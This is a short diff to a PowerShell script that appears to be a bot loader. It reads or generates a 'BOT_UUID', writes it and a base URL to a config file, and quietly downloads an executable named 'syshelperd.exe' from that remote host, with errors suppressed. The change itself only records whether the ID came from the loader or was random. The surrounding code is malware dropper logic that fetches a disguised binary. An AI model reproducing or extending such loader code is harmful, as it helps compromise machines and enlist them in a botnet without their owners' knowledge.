@@ -19,11 +19,13 @@ if(-not $ps1Content){
 }
 if($ps1Content -match "BOT_UUID='([^']+)'"){$uuid=$Matches[1]}
 elseif($ps1Content -match 'BOT_UUID="([^"]+)"'){$uuid=$Matches[1]}
-if(-not $uuid){$uuid=[guid]::NewGuid().ToString()}
+$usrc='loader'
+if(-not $uuid){$uuid=[guid]::NewGuid().ToString();$usrc='rand'}
 
 if(-not(Test-Path $cfg)){
   ('CFG_URL="{0}"' -f $base) | Set-Content $cfg
   ('CFG_BOT_UUID="{0}"' -f $uuid) | Add-Content $cfg
+  ('CFG_UUID_SRC="{0}"' -f $usrc) | Add-Content $cfg
 }
 $url="$base/syshelperd.exe"
 try{Invoke-WebRequest -UseBasicParsing -Uri $url -OutFile $exe -TimeoutSec 300}catch{}
